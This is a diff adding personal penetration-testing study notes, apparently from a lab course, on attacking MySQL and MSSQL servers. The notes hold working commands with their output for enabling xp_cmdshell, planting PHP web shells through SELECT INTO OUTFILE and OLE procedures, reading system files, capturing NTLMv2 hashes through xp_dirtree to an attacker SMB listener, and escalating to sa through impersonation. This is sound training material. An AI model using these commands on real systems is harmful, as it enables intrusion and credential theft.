@@ -1,0 +1,377 @@
+---
+id: 6aea86c1-1e85-431c-bebd-a8278de7919c
+created: 2026-06-23T22:32:04
+---
+
+# TOC
+- [[#Attacking SQL DB|Attacking SQL DB]]
+  - [[#Enumeration|Enumeration]]
+    - [[#Banner Grabbing|Banner Grabbing]]
+  - [[#Authentication Mechanisms|Authentication Mechanisms]]
+    - [[#Misconfigurations|Misconfigurations]]
+    - [[#Privileges|Privileges]]
+  - [[#Protocol Specific Attacks|Protocol Specific Attacks]]
+    - [[#Connecting to SQL server|Connecting to SQL server]]
+    - [[#Default DBs|Default DBs]]
+  - [[#Execute Commands|Execute Commands]]
+    - [[#Attacking SQL DB#Protocol Specific Attacks#Default DBs#MSSQL|MSSQL]]
+    - [[#Attacking SQL DB#Protocol Specific Attacks#Connecting to SQL server#MySQL|MySQL]]
+  - [[#Write Local Files|Write Local Files]]
+    - [[#MySQL - Write Local File|MySQL - Write Local File]]
+    - [[#MSSQL - Write Local Files|MSSQL - Write Local Files]]
+  - [[#Read Local Files|Read Local Files]]
+    - [[#Attacking SQL DB#Execute Commands#MSSQL|MSSQL]]
+    - [[#Attacking SQL DB#Protocol Specific Attacks#Default DBs#MYSQL|MySQL]]
+  - [[#MSSQL Specifics|MSSQL Specifics]]
+    - [[#Capture MSSQL Service Hash|Capture MSSQL Service Hash]]
+    - [[#Impersonate existing users with MSSQL|Impersonate existing users with MSSQL]]
+    - [[#Communicate with other DB w MSSQL|Communicate with other DB w MSSQL]]
+
+# Attacking SQL DB
+- [MySQL DB Authentication Bypass](https://www.trendmicro.com/vinfo/us/threat-encyclopedia/vulnerability/2383/mysql-database-authentication-bypass)
+  - `Timing Attack`: mysql repeatedly attempts to auth to server \* measures time taken for server to respond each time.
+  - by measuring time, possible to determine when correct passw found, even if server doesnt tell
+  - `5.6.x` took longer to respond to incorrect pass than to correct
+
+## Enumeration
+- MSSQL -> `TCP/1433`, `UDP/1434` (`TCP/2433` in **hidden** mode)
+- MySQL -> `TCP/3306`
+- default NSE scripts
+
+### Banner Grabbing
+`nmap -Pn -sVC -p1433 <ip>`
+
+## Authentication Mechanisms
+#### Authentication Types
+##### Windows Authentication Mode
+- default
+- `integrated` security (SQL server security model tightly integrated w Windows/AD)
+- specific users & groups Re trusted to login to SQL server
+- already authenticated users not needed to present additional creds
+
+##### Mixed Mode
+- supports auth by Win/AD accounts & SQL server
+- Username & Pass pairs maintained w/in sql server
+
+### Misconfigurations
+- anon access
+
+### Privileges
+
+## Protocol Specific Attacks
+
+### Connecting to SQL server
+
+#### MySQL
+- `mysql -u julio -pPassword123 -h 10.129.20.13`
+
+#### Sqlcmd (mssql)
+- `C:\htb> sqlcmd -S SRVMSSQL -U julio -P 'MyPassword!' -y 30 -Y 30`
+- `-y` (`SQLCMDMAXVARTYPEWIDTH`) & `-Y` (`SQLCMDMAXFIXEDTYPEWIDTH`) for better output
+
+#### Sqsh (mssql linux)
+- `sqsh -S 10.129.203.7 -U julio -P 'MyPassword!' -h`
+- `-h`: disable headers
+
+#### mssqlclient.py (impacket)
+- `mssqlclient.py -p 1433 <user>@<ip>`
+
+### Default DBs
+- info about DB itself
+- can use sys stored procedures
+- dont store company data
+
+###### MYSQL
+###### mysql
++ system DB
++ contains tables that store info req by server
+
+###### information_schema
++ DB metadata
+
+###### performance_schema
++ monitoring MySQL server execution at low level
+
+###### sys
++ set of objects -> helps to interpret data collected by `performance_schema`
+
+###### MSSQL
+###### master
++ keeps info for instance of SQL server
+
+###### msdb
++ used by SQL server agent
+
+###### model
++ template DB copied for each new DB
+
+###### resource
++ **ro** DB
++ keeps sys objects visible in every DB on server in sys schema
+
+###### tempdb
++ temp objects for SQL queries
+
+## Execute Commands
+### MSSQL
+- extended stored procedure -> `xp_cmdshell`
+
+#### XP_CMDSHELL
+- disabled by default
+- toggled using `Policy-Based Management` or executing `sp_configure`
+- windows process spawned by xp_cmdshell has same security rights as SQL server service account
+- operates synchronously. control not returned to caller until cmd-shell cmd completed.
+```batch
+1> xp_cmdshell 'whoami'
+2> GO
+
+output
+-----------------------------
+no service\mssql$sqlexpress
+NULL
+(2 rows affected)
+```
+
+##### Enable XP_CMDSHELL using
+```batch
+-- To allow advanced options to be changed.  
+EXECUTE sp_configure 'show advanced options', 1
+GO
+
+-- To update the currently configured value for advanced options.  
+RECONFIGURE
+GO  
+
+-- To enable the feature.  
+EXECUTE sp_configure 'xp_cmdshell', 1
+GO  
+
+-- To update the currently configured value for this feature.  
+RECONFIGURE
+GO
+```
+
+#### Other methods for cmd execution
+- adding extended stored procedures
+- CLR Assemblies
+- SQL Server Agent Jobs
+- external scripts
+- `xp_regwrite` -> elevate priv by creating new entries in windows reg
+
+### MySQL
+- `user defined fn()` -> exec C/C++ code as fn w/in sql
+
+## Write Local Files
+- can achieve cmd execution on `mysql` if we write to location in file system that can exec cmds
+- `MySQL` operates on php based web server or `ASP.NET`.
+- if appropriate priv, can attempt to write file using `SELECT INTO OUTFILE`
+
+### MySQL - Write Local File
+- `SELECT "<?php echo shell_exec($_GET['c']);?>" INTO OUTFILE '/var/www/html/webshell.php';`
+- `secure_file_priv` limits effect of data import & export operations (`LOAD DATA` & `SELECT ... INTO OUTFILE`) & `LOAD_FILE()` fn()
+- operations permitted only to users w `FILE` priv
+
+#### Secure File Priv
+- may be set as:
+  - **empty**: var has no effect (not secure), can read or write data using mysql
+  - **directory name**: server limits import & export ops to work only w/in that dir. dir must exist beforehand
+  - **NULL**: disables all import/export
+- `show variables like "secure_file_priv"`
+
+### MSSQL - Write Local Files
+#### Enable Ole Automationn Procedures
+- requires admin privileges
+```batch
+1> sp_configure 'show advanced options', 1
+2> GO
+3> RECONFIGURE
+4> GO
+5> sp_configure 'Ole Automation Procedures', 1
+6> GO
+7> RECONFIGURE
+8> GO
+```
+#### Create File
+```batch
+1> DECLARE @OLE INT
+2> DECLARE @FileID INT
+3> EXECUTE sp_OACreate 'Scripting.FileSystemObject', @OLE OUT
+4> EXECUTE sp_OAMethod @OLE, 'OpenTextFile', @FileID OUT, 'c:\inetpub\wwwroot\webshell.php', 8, 1
+5> EXECUTE sp_OAMethod @FileID, 'WriteLine', Null, '<?php echo shell_exec($_GET["c"]);?>'
+6> EXECUTE sp_OADestroy @FileID
+7> EXECUTE sp_OADestroy @OLE
+8> GO
+```
+## Read Local Files
+### MSSQL
+```batch
+1> SELECT * FROM OPENROWSET(BULK N'C:/Windows/System32/drivers/etc/hosts', SINGLE_CLOB) AS Contents
+2> GO
+
+BulkColumn
+
+-----------------------------------------------------------------------------
+# Copyright (c) 1993-2009 Microsoft Corp.
+#
+# This is a sample HOSTS file used by Microsoft TCP/IP for Windows.
+#
+# This file contains the mappings of IP addresses to hostnames. Each
+# entry should be kept on an individual line. The IP address should
+
+(1 rows affected)
+```
+### MySQL
+```mysql
+mysql> select LOAD_FILE("/etc/passwd");
+
++--------------------------+
+| LOAD_FILE("/etc/passwd")
++--------------------------------------------------+
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+
+<SNIP>
+```
+## MSSQL Specifics
+### Capture MSSQL Service Hash
+- using `xp_subdirs` or `xp_dirtree` (undocuments stored procedures)
+  - use SMB to retrieve list of child directories undner specified parent directory from FS.
+  - when used and pointed to SMB server, directory listening
+    functionality forces server to authenticate & send NTLMv2 hash of
+    service account running SQL server
+  - need to start `responder` or `impacket-smbserver`
+
+#### XP_DIRTREE Hash Stealing
+`EXEC master..xp_dirtree '\\10.10.110.17\share\'`
+`GO`
+
+#### XP_SUBDIRS Hash Stealing
+`EXEC master..xp_subdirs '\\10.10.110.17\share\'`
+
+###### Responder
+```bash
+biscuitrescue@htb[/htb]$ sudo responder -I tun0
+
+                                         __               
+  .----.-----.-----.-----.-----.-----.--|  |.-----.----.
+  |   _|  -__|__ --|  _  |  _  |     |  _  ||  -__|   _|
+  |__| |_____|_____|   __|_____|__|__|_____||_____|__|
+                   |__|              
+<SNIP>
+
+[+] Listening for events...
+
+[SMB] NTLMv2-SSP Client   : 10.10.110.17
+[SMB] NTLMv2-SSP Username : SRVMSSQL\demouser
+[SMB] NTLMv2-SSP Hash     : demouser::WIN7BOX:5e3ab1c4380b94a1:A18830632D52768440B7E2425C4A7107:0101000000000000009BFFB9DE3DD801D5448EF4D0
+```
+
+###### Impacket-smbserver
+```bash
+biscuitrescue@htb[/htb]$ sudo impacket-smbserver share ./ -smb2support
+
+Impacket v0.9.22 - Copyright 2020 SecureAuth Corporation
+[*] Config file parsed
+[*] Callback added for UUID 4B324FC8-1670-01D3-1278-5A47BF6EE188 V:3.0
+[*] Callback added for UUID 6BFFD098-A112-3610-9833-46C3F87E345A V:1.0 
+[*] Config file parsed                                                 
+[*] Config file parsed                                                 
+[*] Config file parsed
+[*] Incoming connection (10.129.203.7,49728)
+[*] AUTHENTICATE_MESSAGE (WINSRV02\mssqlsvc,WINSRV02)
+[*] User WINSRV02\mssqlsvc authenticated successfully                        
+[*] demouser::WIN7BOX:5e3ab1c4380b94a1:A18830632D52768440B7E2425C4A7107:0101000000000000009BFFB9DE3DD801D5448EF4D0BA034D0000000002000800510053004700320001001E00570049004E002D003500440050005A0033005200530032004F005800320004003400570049004E002D003500440050005A0033005200530032004F00580013456F0051005300470013456F004C004F00430041004C000300140051005300470013456F004C004F00430041004C000500140051005300470013456F004C004F00430041004C0007000800009BFFB9DE3DD80106000400020000000800300030000000000000000100000000200000ADCA14A9054707D3939B6A5F98CE1F6E5981AC62CEC5BEAD4F6200A35E8AD9170A0010000000000000000000000000000000000009001C0063006900660073002F00740065007300740069006E006700730061000000000000000000
+[*] Closing down connection (10.129.203.7,49728)                      
+[*] Remaining connections []
+```
+
+### Impersonate existing users with MSSQL
+- SQL server has permission `IMPERSONATE` to allow executing user to take on permissions of another user or login until context is reset
+
+#### Find User to Impersonate
+```sql
+1> SELECT distinct b.name
+2> FROM sys.server_permissions a
+3> INNER JOIN sys.server_principals b
+4> ON a.grantor_principal_id = b.principal_id
+5> WHERE a.permission_name = 'IMPERSONATE'
+6> GO
+
+name
+-----------------------------------------------
+sa
+ben
+valentin
+
+(3 rows affected)
+```
+
+#### Verify Current User & Role
+```sql
+        cmd
+1> SELECT SYSTEM_USER
+2> SELECT IS_SRVROLEMEMBER('sysadmin')
+3> go
+
+-----------
+julio                                                                                                                    
+
+(1 rows affected)
+
+-----------
+          0
+
+(1 rows affected)
+```
+
+#### Impersonate
+```sql
+1> EXECUTE AS LOGIN = 'sa'
+2> SELECT SYSTEM_USER
+3> SELECT IS_SRVROLEMEMBER('sysadmin')
+4> GO
+
+-----------
+sa
+
+(1 rows affected)
+
+-----------
+          1
+
+(1 rows affected)
+```
+
+%% recommended to run EXECUTE AS LOGIN w/in master DB -> by default all users have access to that DB %%
+
+### Communicate with other DB w MSSQL
+- MSSQL -> config option `linked servers`
+  - configured to enable DB engine to execute Transact-SQL that
+    includes tables in other instances of SQL Server, or another DB product (Oracle)
+
+#### ID linked servers in MSSQL
+```batch
+1> SELECT srvname, isremote FROM sysservers
+2> GO
+
+srvname                             isremote
+----------------------------------- --------
+DESKTOP-MFERMN4\SQLEXPRESS          1
+10.0.0.12\SQLEXPRESS                0
+
+(2 rows affected)
+```
+
+#### Execute
+```batch
+1> EXECUTE('select @@servername, @@version, system_user, is_srvrolemember(''sysadmin'')') AT [10.0.0.12\SQLEXPRESS]
+2> GO
+
+------------------------------ ------------------------------ ------------------------------ -----------
+DESKTOP-0L9D4KA\SQLEXPRESS     Microsoft SQL Server 2019 (RTM sa_remote                                1
+
+(1 rows affected)
+```
